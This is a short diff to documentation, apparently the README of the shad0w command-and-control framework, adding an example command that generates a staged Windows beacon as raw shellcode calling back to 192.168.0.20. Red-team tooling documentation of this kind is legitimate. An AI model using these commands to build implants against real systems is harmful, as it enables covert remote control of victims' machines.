@@ -209,6 +209,12 @@ Generate a secure static beacon in ShellCode format. Size: 661664 bytes
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.raw
 ```
 
+Generate a secure staged beacon in ShellCode format. Size:  336080 bytes
+
+```
+shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f raw -o update-staged.raw
+```
+
 # Setting Up the C2
 
 Each user must spin up their own C2 instance. This is done by using the `listen` argument when calling shad0w.
